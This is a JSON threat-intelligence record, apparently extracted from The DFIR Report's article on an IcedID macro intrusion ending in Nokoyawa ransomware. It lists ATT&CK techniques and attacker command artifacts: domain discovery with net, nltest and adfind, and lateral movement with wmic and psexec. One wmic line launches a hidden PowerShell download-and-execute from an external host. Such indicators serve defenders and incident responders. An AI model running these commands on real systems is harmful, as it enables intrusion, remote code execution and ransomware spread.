@@ -1,0 +1,253 @@
+{
+ "id": "2023-05-22-dfir-report-icedid-macro-ends-in-nokoyawa-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "IcedID Macro Ends in Nokoyawa Ransomware",
+ "url": "https://thedfirreport.com/2023/05/22/icedid-macro-ends-in-nokoyawa-ransomware/",
+ "published": "2023-05-22",
+ "summary": "Threat actors have moved to other means of initial access, such as ISO files combined with LNKs or OneNote payloads, but some appearances of VBA macros in Office documents can still be seen in use. In this case we document an incident taking place during Q4 of 2022 consisting of threat actors targeting Italian organizations […]",
+ "techniques": [
+  "T1021.006",
+  "T1047",
+  "T1021.002",
+  "T1021.001",
+  "T1071",
+  "T1134.001",
+  "T1087.001",
+  "T1087.002",
+  "T1071.001",
+  "T1059.003",
+  "T1059.001",
+  "T1059.005",
+  "T1486",
+  "T1482",
+  "T1083",
+  "T1070.004",
+  "T1036.003",
+  "T1566.001",
+  "T1055",
+  "T1018",
+  "T1053.005",
+  "T1218.011",
+  "T1016",
+  "T1078",
+  "T1552.001",
+  "T1204.002",
+  "T1041",
+  "T1560.001",
+  "T1105",
+  "T1102",
+  "T1003.001",
+  "T1219"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /c c:\\windows\\temp\\1.bat",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\1.dll",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\svchost.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\lsass.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\sysmon64.exe -z syscliprpc9E7B7D3FAF371803",
+   "program": "sysmon64.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\syswow64\\regsvr32.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Computers\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"enterprise admins\" /dom",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"administrators\" /dom",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net1 config workstation",
+   "program": "net1.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -gcb -sc trustdmp",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f (objectcategory=group)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectCategory=subnet)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f (objectcategory=organizationalUnit)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f objectcategory=computer",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f (objectcategory=person)",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C wmic /node:\"REDACTED\" /user:\"USER\" /password:\"REDACTED\" os get caption",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\\\Windows\\\\System32\\\\wbem\\\\wmic.exe /node:REDACTED process call create \\\"\"cmd.exe /c powershell.exe -nop -w hidden -c \\\"\"\\\"\"IEX ((new-object net.webclient).downloadstring('https://aicsoftware.com:757/coin'))\\\"\"\\\"\"\"",
+   "program": "wmic.exe",
+   "section": "T1047 WMI"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C wmic /node:\"REDACTED\" process call create \"c:\\windows\\system32\\rundll32.exe c:\\windows\\temp\\1.dll, DllRegisterServer",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "T1047 WMI"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:REDACTED /user:DOMAIN\\USER /password:REDACTED process call create cmd.exe /c copy \\\\REDACTED\\c$\\windows\\temp\\p.bat c:\\windows\\temp",
+   "program": "wmic.exe",
+   "section": "T1047 WMI"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy \\\\REDACTED\\c$\\windows\\temp\\p.bat c:\\windows\\temp\\",
+   "program": "cmd.exe",
+   "section": "T1021.002 Remote Services: SMB/Windows Admin Shares"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:\"TARGET_HOST_IP\" /user:\"DOMAIN\\USER\" /password:\"PASSWORD\" process call create \"cmd.exe /c copy \\\\SOURCE_SERVER_IP\\c$\\windows\\temp\\p.bat c:\\windows\\temp\\\"",
+   "program": "wmic.exe",
+   "truncated": true,
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy \\\\SOURCE_SERVER_IP\\c$\\windows\\temp\\k.exe c:\\windows\\temp\\",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\k.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe \\\\TARGET_HOST_IP -u DOMAIN\\USER -p \"PASSWORD\" -s -d -h -r mstdc -accepteula -nobanner c:\\windows\\temp\\p.bat",
+   "program": "psexec.exe",
+   "section": "Impact"
+  }
+ ]
+}
